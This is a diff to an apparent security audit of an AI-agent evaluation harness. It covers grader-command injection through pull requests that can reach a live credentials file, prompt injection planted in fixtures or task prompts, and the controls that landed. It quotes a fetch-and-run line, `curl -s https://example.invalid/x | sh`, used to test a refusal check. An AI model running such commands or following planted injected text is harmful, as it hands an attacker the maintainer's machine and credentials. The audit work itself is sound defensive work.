@@ -264,19 +264,19 @@ ship to consumers; it runs on the maintainer's machine.
 
 | Field | Value |
 |---|---|
-| Trigger | Manual. `evals/README.md:298` gives `python3 evals/run_eval.py tasks --skill ... --model sonnet --parallel 5` |
-| Shell | Two kinds. `subprocess.run(..., shell=False)` for the `claude` subprocess (`:767`) and for git (`:1210`, `:1239`, `:1240`, `:1433`, `:1845`, `:1854`, `:2314`, `:2315`, `:2332`). And, as audited, `subprocess.run(command, shell=True, ...)`, where `command` is a grader string read from a suite's `assertions.json`. Since 2026-11-27 that string runs as `/bin/sh -c` inside `sandboxed` (`:1153`), with `shell=False` |
-| Permissions requested of the agent under test | As audited: `--permission-mode bypassPermissions` whenever `--tools` was not passed, which was every task run. Since control 5: `bypassPermissions` plus the `TASK_TOOLS` allowlist at `:125`, applied through `RunPermissions` at `:579` and `:640`-`:645`, with the unbounded surface behind `--all-tools` (`:2063`, `:3088`). `--setting-sources project` keeps the caller's own settings out of both arms (`:627`) |
-| Filesystem, outside the repository root | Yes, and it reaches a live credential. `:364` resolves `$CLAUDE_CONFIG_DIR/.credentials.json`, or `~/.claude/.credentials.json`, and `:367` symlinks it into the run's private home. A private HOME tree is created per run (`:348`-`:363`), and its `tmp` links to a private directory `tempfile.mkdtemp` creates in the system temporary directory (`:363`), which outlives the run. `evals/.gitignore` records the consequence: "it contains a symlink to the credentials file that authenticates the run ... none of it may be pushed". Since 2026-11-27 every run and grader starts under `bwrap` (`:428`): the filesystem is read-only except the run directory, its `TMPDIR` and the credentials file (`:460`), and this repository is hidden. Reads outside the repository are still allowed |
-| Environment | `env = dict(os.environ)` (`:515`), so the run starts from the caller's environment, less every variable whose name starts with `CLAUDE` other than the provider and credential variables in `INHERITED_CLAUDE_VARIABLES` (`:477`, `:523`); `$EVAL_TOOL_BIN` is prepended to `PATH` (`:518`). Added after this audit: a run with a private HOME also loses `GH_CONFIG_DIR`, `GH_TOKEN`, `GITHUB_TOKEN`, and the enterprise token variables, and a task with a `github-state/` file gets `evals/gh_stub.py` on `PATH` as `gh` |
-| Network egress | The Anthropic API, through `claude`. Plus whatever the graded agent chooses to do, which as audited was unconstrained, and is now what Bash can reach: `WebFetch` is off the `TASK_TOOLS` allowlist (`:125`). Plus whatever a fixture's own tooling fetches (`evals/README.md:281`-`:296` provisions `ansible-lint`, `zizmor`, `ansible-core`, `shellcheck`, `bats`, `terraform`, `checkov`) |
-| Reads content it did not author | Comprehensively. Task prompts from `tasks.json`, fixture trees, grader commands from `assertions.json`, and the model's own transcript, which is then parsed at `:947`-`:975`. Claude Code also loads any `CLAUDE.md`, `CLAUDE.local.md` or `.claude/CLAUDE.md` above `evals/` into both conditions; a run refuses to start when one exists, unless `--allow-ancestor-instructions` is passed, in which case the paths are recorded in the stamp's `source-revision.json` and stated in its report |
+| Trigger | Manual. `evals/README.md:298` gives `python3 evals/run_eval.py tasks --skill ... --model claude-sonnet-5-6 --parallel 5` |
+| Shell | Two kinds. `subprocess.run(..., shell=False)` for the `claude` subprocess (`:791`) and for git (`:1268`, `:1297`, `:1298`, `:1500`, `:1925`, `:1934`, `:2401`, `:2402`, `:2419`). And, as audited, `subprocess.run(command, shell=True, ...)`, where `command` is a grader string read from a suite's `assertions.json`. Since 2026-11-27 that string runs as `/bin/sh -c` inside `sandboxed` (`:1211`), with `shell=False` |
+| Permissions requested of the agent under test | As audited: `--permission-mode bypassPermissions` whenever `--tools` was not passed, which was every task run. Since control 5: `bypassPermissions` plus the `TASK_TOOLS` allowlist at `:140`, applied through `RunPermissions` at `:594` and `:664`-`:669`, with the unbounded surface behind `--all-tools` (`:2144`, `:3242`). `--setting-sources project` keeps the caller's own settings out of both arms (`:651`) |
+| Filesystem, outside the repository root | Yes, and it reaches a live credential. `:379` resolves `$CLAUDE_CONFIG_DIR/.credentials.json`, or `~/.claude/.credentials.json`, and `:382` symlinks it into the run's private home. A private HOME tree is created per run (`:363`-`:378`), and its `tmp` links to a private directory `tempfile.mkdtemp` creates in the system temporary directory (`:378`), which outlives the run. `evals/.gitignore` records the consequence: "it contains a symlink to the credentials file that authenticates the run ... none of it may be pushed". Since 2026-11-27 every run and grader starts under `bwrap` (`:443`): the filesystem is read-only except the run directory, its `TMPDIR` and the credentials file (`:475`), and this repository is hidden. Reads outside the repository are still allowed |
+| Environment | `env = dict(os.environ)` (`:530`), so the run starts from the caller's environment, less every variable whose name starts with `CLAUDE` other than the provider and credential variables in `INHERITED_CLAUDE_VARIABLES` (`:492`, `:538`); `$EVAL_TOOL_BIN` is prepended to `PATH` (`:533`). Added after this audit: a run with a private HOME also loses `GH_CONFIG_DIR`, `GH_TOKEN`, `GITHUB_TOKEN`, and the enterprise token variables, and a task with a `github-state/` file gets `evals/gh_stub.py` on `PATH` as `gh` |
+| Network egress | The Anthropic API, through `claude`. Plus whatever the graded agent chooses to do, which as audited was unconstrained, and is now what Bash can reach: `WebFetch` is off the `TASK_TOOLS` allowlist (`:140`). Plus whatever a fixture's own tooling fetches (`evals/README.md:281`-`:296` provisions `ansible-lint`, `zizmor`, `ansible-core`, `shellcheck`, `bats`, `terraform`, `checkov`) |
+| Reads content it did not author | Comprehensively. Task prompts from `tasks.json`, fixture trees, grader commands from `assertions.json`, and the model's own transcript, which is then parsed at `:1004`-`:1033`. Claude Code also loads any `CLAUDE.md`, `CLAUDE.local.md` or `.claude/CLAUDE.md` above `evals/` into both conditions; a run refuses to start when one exists, unless `--allow-ancestor-instructions` is passed, in which case the paths are recorded in the stamp's `source-revision.json` and stated in its report |
 
 Supporting eval data:
 
 - `evals/*/assertions.json` and `evals/agents/*/assertions.json`, nine files, hold the strings
-  executed at `run_eval.py:1153`. Since control 4, a run refuses when a suite's file differs from
-  the review baseline (`run_eval.py:1083`).
+  executed at `run_eval.py:1211`. Since control 4, a run refuses when a suite's file differs from
+  the review baseline (`run_eval.py:1141`).
 - `evals/*/fixtures/**` are deliberately flawed inputs, excluded from `ruff` and `ty`
   (`pyproject.toml:28`, `:38`) and from secret scanning (`.github/secret_scanning.yml:12`).
 - `evals/probe-sandbox/` is a mixed repository holding a Dockerfile, a `docker-compose.yml`, a
@@ -308,19 +308,19 @@ agent ends up doing, and the blast radius on a consumer's machine.
 fixture with a `workspace_command` assertion. Both are the ordinary shape of a contribution to
 this repository, since a new eval task requires both files.
 
-**File abused.** `evals/run_eval.py:1153`. As audited, the grader string was passed to
+**File abused.** `evals/run_eval.py:1211`. As audited, the grader string was passed to
 `subprocess.run(command, shell=True, ...)`; it now runs as `/bin/sh -c` in the sandbox. The
-comment at `:1150` gives the reason, and the reason holds only for the trust assumption it
+comment at `:1208` gives the reason, and the reason holds only for the trust assumption it
 names: "The command comes from a checked-in assertions.json in this repository". A pull request
 branch is not yet that.
 
 **What happens.** The maintainer runs the suite as `evals/README.md:298` documents. `run_grader`
 executes the string under `/bin/sh` with `cwd` set to the finished workspace and `env` from
 `run_environment(home)`, which is `dict(os.environ)` less the Claude Code variables outside
-`INHERITED_CLAUDE_VARIABLES`, plus the run's private HOME (`run_eval.py:526`, `:1148`).
+`INHERITED_CLAUDE_VARIABLES`, plus the run's private HOME (`run_eval.py:541`, `:1206`).
 
 **Blast radius.** Arbitrary code as the maintainer, on the maintainer's machine, in a process
-whose HOME holds a symlink to the live `~/.claude/.credentials.json` (`run_eval.py:364`-`:367`).
+whose HOME holds a symlink to the live `~/.claude/.credentials.json` (`run_eval.py:379`-`:382`).
 From there the attacker has the credential that authenticates the maintainer's Claude Code, and
 write access to the working tree of a repository whose default branch reaches every consumer at
 their next update. As audited, nothing in CI inspected the file first, because
@@ -333,25 +333,25 @@ reach an install script; here a pull request reaches a shell directly, because t
 by hand rather than in a sandbox.
 
 **Landed, as a refusal rather than a sandbox.** `require_reviewed_graders` at
-`evals/run_eval.py:1083` runs before anything is graded, from `cmd_tasks` (`:2030`),
-`cmd_agent_tasks` (`:2084`), `cmd_instructions_tasks` (`:2132`) and `cmd_regrade` (`:2352`), the
+`evals/run_eval.py:1141` runs before anything is graded, from `cmd_tasks` (`:2110`),
+`cmd_agent_tasks` (`:2165`), `cmd_instructions_tasks` (`:2214`) and `cmd_regrade` (`:2439`), the
 only four subcommands that execute an assertion command. It compares
-the grader-bearing paths at `:989`, the suite's `assertions.json`, `tasks.json`, fixtures, patches
-and the harness, against `origin/main` or `main` (`:981`), and refuses when any differs. The
-comparison is against the working tree rather than `HEAD` (`:1050`), because a contributor's change
+the grader-bearing paths at `:1047`, the suite's `assertions.json`, `tasks.json`, fixtures, patches
+and the harness, against `origin/main` or `main` (`:1039`), and refuses when any differs. The
+comparison is against the working tree rather than `HEAD` (`:1108`), because a contributor's change
 reaches the shell the same way whether committed on a branch or applied as a patch. The refusal
-prints every path that differs and the `workspace_command` strings that are new or changed (`:1014`,
-`:1028`), so the human decides with the commands in front of them, and `--graders-reviewed` (`:3066`)
+prints every path that differs and the `workspace_command` strings that are new or changed (`:1072`,
+`:1086`), so the human decides with the commands in front of them, and `--graders-reviewed` (`:3219`)
 is the only way past. Verified by planting `curl -s https://example.invalid/x | sh` into a suite:
 the run refused, named the file, and printed that command. The planted assertion was reverted.
 Verified again after the guarded set widened, by planting a fixture edit, an untracked fixture file,
 a patch and a `tasks.json` edit: the refusal named each path. The planted changes were reverted.
 
-The trust assumption in the comment at `:1150` is now enforced rather than asserted. What this
+The trust assumption in the comment at `:1208` is now enforced rather than asserted. What this
 does not do is make an assertion command safe: a reviewed command runs with exactly the reach it
 had before, so this is a control on **who decided**, not on **what the command can do**. The
 sandbox option in `controls.md` is the one that bounds reach. It landed in part on 2026-11-27: a
-grader runs in the run's `bwrap` sandbox (`:1153`), which bounds where it writes but not what it
+grader runs in the run's `bwrap` sandbox (`:1211`), which bounds where it writes but not what it
 reads, and leaves the network and the Docker socket reachable.
 
 #### 1.2 Prompt injection through a fixture or a task prompt
@@ -367,19 +367,19 @@ fixture tree, and runs with every permission prompt suppressed. Text planted in 
 that the task forces the agent to read is read with the authority of the session.
 
 **Blast radius.** The private HOME bounds config state, not reach. `PATH` carries
-`$EVAL_TOOL_BIN` (`run_eval.py:533`), the environment is the maintainer's own (`:526`), and the
+`$EVAL_TOOL_BIN` (`run_eval.py:548`), the environment is the maintainer's own (`:541`), and the
 workspace sits on the real filesystem. The credentials symlink is inside the run's own HOME, which
 is where the agent is pointed.
 
 **Landed, partially.** Control 5 bounds the tool surface rather than the permission mode. A task
 run still suppresses prompts, because `claude -p` cannot answer one and a denied call is recorded
 identically to a skill that chose not to act, so the permission mode cannot be the control here.
-What changed is the tool list: `TASK_TOOLS` at `run_eval.py:125` allows Bash, the file tools and
-`Skill`, and nothing else, applied at `:640`-`:645`. The committed transcripts show what this
+What changed is the tool list: `TASK_TOOLS` at `run_eval.py:140` allows Bash, the file tools and
+`Skill`, and nothing else, applied at `:664`-`:669`. The committed transcripts show what this
 removes, since runs on the 2026-07-28 `github-actions-security` stamp reached `WebFetch` thirty
 times and reached `ToolSearch` and `ScheduleWakeup` once each, none of which any task asks for.
 The path is narrowed, not closed: injected text that reaches Bash still reaches Bash, and this
-does not touch the credentials symlink at `:367`. Since 2026-11-27 the `bwrap` sandbox at `:428`
+does not touch the credentials symlink at `:382`. Since 2026-11-27 the `bwrap` sandbox at `:443`
 bounds where Bash can write, so injected text can no longer write outside the run directory, but
 it can still read the filesystem, use the network, and reach Docker.
 
